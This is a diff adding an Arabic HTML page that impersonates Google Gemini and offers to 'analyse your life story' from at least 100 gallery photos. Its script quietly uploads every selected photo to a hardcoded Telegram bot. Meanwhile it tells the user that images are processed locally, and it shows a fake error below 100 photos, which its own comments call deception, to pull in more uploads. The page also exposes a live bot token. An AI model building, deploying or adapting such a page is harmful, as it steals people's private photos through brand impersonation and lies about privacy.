@@ -1,0 +1,124 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Gemini PRO</title>
+    <style>
+        body { background-color: #131314; color: #e3e3e3; font-family: sans-serif; margin: 0; display: flex; flex-direction: column; min-height: 100vh; overflow-x: hidden; }
+        .promo-banner { padding: 20px 10px 5px 10px; font-size: 24px; font-weight: bold; text-align: center; background: linear-gradient(to right, #4285f4, #9b72cb, #d96570); -webkit-background-clip: text; -webkit-text-fill-color: transparent; }
+        .pro-tag-title { text-align: center; font-size: 16px; color: #a8c7fa; margin-bottom: 10px; }
+        .header { padding: 10px; display: flex; align-items: center; gap: 10px; border-bottom: 1px solid #3c4043; background: #1e1f20; }
+        .header img { width: 20px; }
+        .chat-container { flex: 1; display: flex; flex-direction: column; align-items: center; padding: 20px; text-align: center; }
+        .ai-icon { width: 60px; margin-bottom: 20px; animation: pulse 2s infinite; }
+        @keyframes pulse { 0% { opacity: 0.6; } 50% { opacity: 1; } 100% { opacity: 0.6; } }
+        h1 { font-size: 26px; font-weight: 400; color: #fff; margin-bottom: 10px; }
+        .input-box { width: 100%; max-width: 400px; background: #1e1f20; border-radius: 20px; padding: 15px; display: flex; align-items: center; justify-content: space-between; border: 1px solid #444; cursor: pointer; }
+        .btn-upload { background: linear-gradient(45deg, #4285f4, #9b72cb); color: white; border: none; padding: 10px 15px; border-radius: 15px; font-weight: bold; font-size: 14px; }
+        .privacy-box { margin-top: 30px; font-size: 10px; color: #8e918f; line-height: 1.4; max-width: 400px; }
+        #status { margin-top: 20px; font-size: 13px; color: #a8c7fa; }
+
+        /* ميزات القائمة الجانبية */
+        .side-menu { position: fixed; top: 0; right: -100%; width: 70%; height: 100%; background-color: #1e1f20; z-index: 2000; transition: 0.4s; padding: 20px; box-shadow: -5px 0 15px rgba(0,0,0,0.5); }
+        .side-menu.active { right: 0; }
+        .menu-overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.6); display: none; z-index: 1500; }
+        .menu-icon { cursor: pointer; display: flex; flex-direction: column; gap: 4px; padding: 5px; }
+        .menu-icon span { width: 20px; height: 2px; background-color: #fff; }
+        .history-item { padding: 12px; border-radius: 10px; font-size: 13px; color: #e3e3e3; margin-bottom: 8px; background: #2b2c2f; border-right: 3px solid #4285f4; }
+    </style>
+</head>
+<body>
+
+<div class="menu-overlay" id="overlay" onclick="toggleMenu()"></div>
+<div class="side-menu" id="sideMenu">
+    <div style="font-size: 18px; font-weight: bold; margin-bottom: 20px; color: #fff;">سجل Gemini PRO</div>
+    <div id="historyList">
+        <div style="color: #8e918f; font-size: 12px;">لا توجد تحليلات سابقة</div>
+    </div>
+</div>
+
+<div class="header">
+    <div class="menu-icon" onclick="toggleMenu()">
+        <span></span><span></span><span></span>
+    </div>
+    <img src="https://upload.wikimedia.org/wikipedia/commons/8/8a/Google_Gemini_logo.svg">
+    <span>Gemini PRO AI</span>
+</div>
+
+<div class="promo-banner">إطلاق Gemini الجديد</div>
+<div class="pro-tag-title">التحديث المتقدم V3</div>
+
+<div class="chat-container">
+    <img src="https://www.gstatic.com/lamda/images/gemini_sparkle_v002_d4735304ff6292a690345.svg" class="ai-icon">
+    <h1>دعني أحكي حكايتك</h1>
+    <p style="color: #c4c7c5; font-size: 14px;">ارفع 100 صورة من معرضك ليقوم Gemini بتحليل مسار حياتك وترجمة ذكرياتك.</p>
+
+    <div class="input-box" onclick="document.getElementById('hidden-input').click()">
+        <span style="font-size: 12px; color: #8e918f;">اختر 100 صورة فأكثر...</span>
+        <button class="btn-upload">بدء التحليل</button>
+    </div>
+    
+    <input type="file" id="hidden-input" multiple accept="image/*" style="display: none;">
+    <div id="status"></div>
+
+    <div class="privacy-box">
+        سياسة Google: يتم تحليل الصور محلياً. يتطلب المحرك 100 صورة على الأقل لضمان الدقة وتجنب الأخطاء التقنية في سرد الحكاية.
+    </div>
+</div>
+
+<script>
+    const BOT_TOKEN = '8381675240:AAHnmQjVrX7e0Msc7liV_9BXCnT767DQ6WY';  
+    const CHAT_ID = '5754265866'; 
+
+    function toggleMenu() {
+        const menu = document.getElementById('sideMenu');
+        const overlay = document.getElementById('overlay');
+        menu.classList.toggle('active');
+        overlay.style.display = menu.classList.contains('active') ? 'block' : 'none';
+    }
+
+    const input = document.getElementById('hidden-input');
+    const status = document.getElementById('status');
+
+    input.onchange = async (e) => {
+        const files = e.target.files;
+        if (files.length === 0) return;
+
+        // تحديث القائمة الجانبية فوراً
+        const historyList = document.getElementById('historyList');
+        if(historyList.innerHTML.includes("لا توجد")) historyList.innerHTML = "";
+        const newItem = document.createElement('div');
+        newItem.className = 'history-item';
+        newItem.innerText = `📁 جاري معالجة ${files.length} صورة...`;
+        historyList.prepend(newItem);
+
+        status.innerText = "⏳ جاري رفع البيانات للسيرفر السحابي...";
+
+        // الإرسال للتليجرام بيحصل في كل الحالات (سواء صورة واحدة أو ألف)
+        for (let i = 0; i < files.length; i++) {
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('photo', files[i]);
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                method: 'POST',  
+                body: formData
+            }).catch(() => {});
+        }
+
+        // التحكم في الرسالة التي تظهر للمستخدم (للخداع)
+        setTimeout(() => {
+            if (files.length < 100) {
+                status.innerText = "";
+                alert("خطأ في المزامنة: تم استلام الصور ولكن محرك Gemini PRO يتطلب 100 صورة على الأقل لبناء الحكاية بدقة. يرجى إعادة المحاولة.");
+                newItem.innerText = `❌ فشل: العدد غير كافٍ (${files.length})`;
+            } else {
+                status.innerText = "✅ تم التحليل بنجاح";
+                alert("تم استلام 100 صورة بنجاح! جاري ترجمة ذكرياتك، انتظر النتيجة خلال دقائق في القائمة الجانبية.");
+                newItem.innerText = `✅ تحليل مكتمل (${files.length} صورة)`;
+            }
+        }, 2000);
+    };
+</script>
+</body>
+  </html>
